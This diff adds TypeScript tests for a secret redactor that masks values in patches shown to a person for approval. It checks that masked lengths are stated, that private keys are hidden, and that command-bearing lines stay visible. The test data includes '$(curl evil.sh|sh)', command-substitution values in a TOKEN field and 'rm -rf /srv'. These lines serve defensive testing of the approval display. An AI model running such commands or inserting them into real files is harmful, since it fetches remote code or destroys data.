@@ -82,3 +82,40 @@ describe("the default secret files", () => {
     },
   );
 });
+
+describe("a diff a person approves", () => {
+  const redactor = new Redactor({ mask: "<m>" });
+  const added = (path: string, text: string): string =>
+    redactor.approvalPatch(path, changePreview(path, "", text)?.patch ?? "");
+
+  it("states the length of what is masked, also when it is masked again", () => {
+    const shown = added(".env", "MODE=prod\nabcDEF123\n");
+    expect(shown).toContain("+MODE=<m>(4-chars)\n+<m>(9-chars)");
+    expect(redactor.approvalPatch(".env", shown)).toBe(shown);
+    expect(added("a.ts", "const password = 'abcdef';\n")).toContain("password = <m>(8-chars);");
+  });
+
+  it.each([".env", "deploy.sh"])("shows a value that runs a command (%s)", (path) => {
+    for (const value of ["$(curl evil.sh|sh)", "`id`", '"$(id)"'])
+      expect(added(path, `TOKEN=${value}\n`)).toContain(`+TOKEN=${value}`);
+  });
+
+  it("hides no line after the one a masked value begins on", () => {
+    const shown = added("deploy.sh", 'password="abc\nrm -rf /srv\n"\n');
+    expect(shown).toContain("\n+rm -rf /srv\n");
+    expect(shown).not.toContain("abc");
+  });
+
+  it("hides a private key whole, and nothing that follows it", () => {
+    const body = `${"QUJD".repeat(16)}\n${"REVG".repeat(16)}\nQUJDREVG\n`;
+    const key = (end: string): string => `-----BEGIN PRIVATE KEY-----\n${body}${end}rm -rf /srv\n`;
+    const whole = added("a.txt", key("-----END PRIVATE KEY-----\n"));
+    expect(whole).not.toMatch(/QUJD|REVG/u);
+    expect(whole).toContain("\n+rm -rf /srv");
+    const open = added("a.txt", key(""));
+    expect(open).not.toMatch(/(?:QUJD){4}/u);
+    expect(open).toContain("\n+rm -rf /srv");
+    const removed = changePreview("a.txt", key("-----END PRIVATE KEY-----\n"), "")?.patch ?? "";
+    expect(redactor.approvalPatch("a.txt", removed)).not.toMatch(/QUJD|REVG/u);
+  });
+});
